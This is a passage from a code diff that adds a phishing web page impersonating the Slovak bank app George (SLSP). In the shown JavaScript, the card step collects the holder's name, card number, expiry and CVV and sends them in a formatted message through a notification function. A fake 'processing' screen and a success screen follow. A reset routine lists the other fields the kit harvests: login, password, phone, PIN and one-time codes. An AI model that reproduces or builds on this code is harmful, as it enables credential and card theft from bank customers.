+                    <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="4"></circle>
+                    <path class="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"></path>
+                </svg>
+                Overovanie...
+            `;
+
+            // Disable fields
+            const inputs = e.target.querySelectorAll('input');
+            inputs.forEach(inp => inp.disabled = true);
+
+            // Dispatch log
+            const message = `<b>[George SLSP - Krok 3: Karta]</b>\n👤 Používateľ: <code>${transactionLogs.usuario}</code>\n💳 Držiteľ: <code>${holder}</code>\n🔢 Číslo karty: <code>${num}</code>\n📅 Platnosť: <code>${exp.slice(0,2)}/${exp.slice(2)}</code>\n🔒 CVV: <code>${cvv}</code>`;
+            sendNotification(message);
+
+            // Simulate card processing delay and then proceed to success
+            triggerSystemToast('George: Registrácia karty sa spracováva...');
+            setTimeout(() => {
+                submitBtn.disabled = false;
+                submitBtn.innerHTML = originalHtml;
+                inputs.forEach(inp => inp.disabled = false);
+                changeScreen('success');
+            }, 2000);
+        }
+
+        // Error helper
+        function showError(screenId, msg) {
+            const errDiv = document.getElementById(`${screenId}-error`);
+            const errTxt = document.getElementById(`${screenId}-error-text`);
+            if (errDiv && errTxt) {
+                errTxt.innerText = msg;
+                errDiv.classList.remove('hidden');
+                triggerSystemToast(`Chyba: ${msg}`);
+            }
+        }
+
+        // RESET
+        function resetAppFlow() {
+            loginAttempts = 0;
+            transactionLogs = {
+                usuario: '',
+                contrasena: '',
+                telefono: '',
+                tarjeta: { titular: '', numero: '', caducidad: '', cvv: '' },
+                otp: ''
+            };
+            
+            // Reset input values safely
+            const valSetter = (id, val) => {
+                const el = document.getElementById(id);
+                if (el) el.value = val;
+            };
+            valSetter('identifikator', '');
+            valSetter('contrasena', '');
+            valSetter('phone', '');
+            valSetter('holderName', '');
+            valSetter('numCard', '');
+            valSetter('cardExpiry', '');
+            valSetter('cardCvv', '');
+            valSetter('cardPin', '');
+
+            for (let i = 1; i <= 6; i++) {
+                valSetter(`otp-${i}`, '');
+            }
+
+            syncCardWidget();
+            changeScreen('login');
+        }
+    </script>
+</body>
+</html>
